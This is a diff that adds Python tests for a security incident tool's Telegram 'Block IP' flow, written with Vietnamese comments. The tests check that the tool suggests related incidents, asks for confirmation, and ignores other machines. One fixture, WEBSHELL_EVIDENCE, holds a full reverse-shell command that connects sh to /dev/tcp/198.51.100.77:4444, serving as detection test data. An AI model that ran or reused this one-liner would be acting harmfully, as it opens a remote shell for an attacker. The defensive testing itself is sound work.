@@ -1010,3 +1010,104 @@ def test_unreachable_model_is_told_apart_from_a_model_error():
     assert risk_analyst._is_unreachable(wrapped(ConnectionRefusedError(111, "Connection refused")))
     assert not risk_analyst._is_unreachable(GenerationError("Model output is not JSON"))
     assert not risk_analyst._is_unreachable(GenerationError("Model output was truncated at the token limit"))
+
+
+# ── "Chặn IP" trên cảnh báo không ghi địa chỉ nguồn: gợi ý sự cố liên quan (cờ TELEGRAM_BLOCK_RELATED_ENABLED) ──
+
+WEBSHELL_EVIDENCE = {       # như sự cố thật 26/12: chỉ có tiến trình, địa chỉ chỉ nằm trong dòng lệnh (không tin được)
+    "process": {"pid": 4226, "parent_pid": 1749, "name": "sh", "exe_path": "/bin/dash",
+                "cmdline": "sh -c AB;bash -c '0<&47-;exec 47<>/dev/tcp/198.51.100.77/4444;sh <&47 >&47 2>&47'"},
+    "parent": {"pid": 1749, "name": "ircd"},
+}
+
+
+def _verified_shell_evidence(dst_ip, holder_parent_pid):
+    return {"network": {"direction": "outbound", "attribution": "inode_verified", "dst_ip": dst_ip, "dst_port": 4444,
+                        "pid": 4228, "process_name": "sh", "socket_id": "IPv4:abc",
+                        "holders": [{"pid": 4227, "parent_pid": holder_parent_pid, "name": "bash"},
+                                    {"pid": 4228, "parent_pid": 4227, "name": "sh"}]}}
+
+
+async def _seed_raw_incident(sf, inc_id, title, evidence, *, created_at, agent_id="victim"):
+    async with sf() as s:
+        s.add(Incident(id=inc_id, title=title, description="x", severity=IncidentSeverity.MEDIUM,
+                       status=IncidentStatus.OPEN, agent_id=agent_id, risk_score=50.0,
+                       detection_evidence=evidence, created_at=created_at))
+        await s.commit()
+
+
+def _buttons(message):
+    return [b for row in (message.get("reply_markup") or {}).get("inline_keyboard", []) for b in row]
+
+
+async def test_block_on_incident_without_ip_points_to_related_incident(sf, monkeypatch):
+    """Sự cố thật 26/12: bấm Chặn IP trên "Webshell Detection" (không có địa chỉ) phải chỉ sang sự cố reverse shell cùng
+    chuỗi tiến trình, và nút bấm mở bước XÁC NHẬN của sự cố đó — chưa tạo lệnh chặn nào."""
+    monkeypatch.setattr(settings, "TELEGRAM_BLOCK_RELATED_ENABLED", True)
+    t0 = _now()
+    await _seed_agent(sf)
+    await _seed_raw_incident(sf, "inc_web", "[MEDIUM] Webshell Detection on Linux", WEBSHELL_EVIDENCE, created_at=t0)
+    await _seed_raw_incident(sf, "inc_scan", "Network service scanning",
+                             {"behavior": {"source_ip": "203.0.113.50", "classification": "scan", "evidence_id": "e9"}},
+                             created_at=t0 - timedelta(seconds=5))
+    await _seed_raw_incident(sf, "inc_shell", "[HIGH] High-Confidence Reverse Shell",
+                             _verified_shell_evidence("203.0.113.60", 4226), created_at=t0 + timedelta(seconds=11))
+    fake = FakeTelegram()
+
+    assert await alerts.handle_callback(sf, fake.bot(), _callback("inc_web", ADMIN, action="b"), ADMIN) is True
+
+    text = fake.sent[-1]["text"]
+    assert "không ghi địa chỉ nguồn" in text and "Chưa có gì bị chặn" in text
+    # cùng chuỗi tiến trình xếp trước, dù sự cố quét cổng gần hơn về thời gian
+    assert text.index("203.0.113.60") < text.index("203.0.113.50")
+    assert "cùng chuỗi tiến trình (PID 4226)" in text
+    assert "198.51.100.77" not in text                       # địa chỉ trong dòng lệnh KHÔNG được đem ra gợi ý
+    assert [b["callback_data"] for b in _buttons(fake.sent[-1])] == ["b:inc_shell", "b:inc_scan"]
+    async with sf() as s:
+        assert await s.scalar(select(func.count()).select_from(IpBlock)) == 0
+
+    # bấm nút gợi ý = bước 1 của chính sự cố có địa chỉ: hỏi xác nhận, vẫn chưa chặn
+    await alerts.handle_callback(sf, fake.bot(), _callback("inc_shell", ADMIN, action="b", cq_id="cq2"), ADMIN)
+    assert "Xác nhận chặn IP" in fake.sent[-1]["text"] and "203.0.113.60" in fake.sent[-1]["text"]
+    assert _buttons(fake.sent[-1])[0]["callback_data"] == "bc:inc_shell"
+    async with sf() as s:
+        assert await s.scalar(select(func.count()).select_from(IpBlock)) == 0
+
+
+async def test_related_hint_is_off_by_default(sf):
+    t0 = _now()
+    await _seed_agent(sf)
+    await _seed_raw_incident(sf, "inc_web", "[MEDIUM] Webshell Detection on Linux", WEBSHELL_EVIDENCE, created_at=t0)
+    await _seed_raw_incident(sf, "inc_shell", "[HIGH] High-Confidence Reverse Shell",
+                             _verified_shell_evidence("203.0.113.60", 4226), created_at=t0 + timedelta(seconds=11))
+    fake = FakeTelegram()
+
+    await alerts.handle_callback(sf, fake.bot(), _callback("inc_web", ADMIN, action="b"), ADMIN)
+
+    assert "không có IP nguồn hợp lệ" in fake.sent[-1]["text"]
+    assert not _buttons(fake.sent[-1])
+    assert fake.answered[0].get("show_alert") is True
+
+
+async def test_related_hint_ignores_other_machines_and_far_away_incidents(sf, monkeypatch):
+    monkeypatch.setattr(settings, "TELEGRAM_BLOCK_RELATED_ENABLED", True)
+    t0 = _now()
+    await _seed_agent(sf)
+    await _seed_agent(sf, "other")
+    await _seed_raw_incident(sf, "inc_web", "[MEDIUM] Webshell Detection on Linux", WEBSHELL_EVIDENCE, created_at=t0)
+    await _seed_raw_incident(sf, "inc_old", "Network service scanning",
+                             {"behavior": {"source_ip": "203.0.113.50", "classification": "scan"}},
+                             created_at=t0 - timedelta(minutes=30))                      # ngoài 10 phút
+    await _seed_raw_incident(sf, "inc_other", "[HIGH] High-Confidence Reverse Shell",
+                             _verified_shell_evidence("203.0.113.60", 4226),
+                             created_at=t0 + timedelta(seconds=5), agent_id="other")     # máy khác
+    await _seed_raw_incident(sf, "inc_noip2", "High Risk Threat Spike", {}, created_at=t0 + timedelta(seconds=9))
+    fake = FakeTelegram()
+
+    await alerts.handle_callback(sf, fake.bot(), _callback("inc_web", ADMIN, action="b"), ADMIN)
+
+    text = fake.sent[-1]["text"]
+    assert "không có IP nguồn hợp lệ" in text and "203.0.113" not in text
+    assert not _buttons(fake.sent[-1])
+    async with sf() as s:
+        assert await s.scalar(select(func.count()).select_from(IpBlock)) == 0
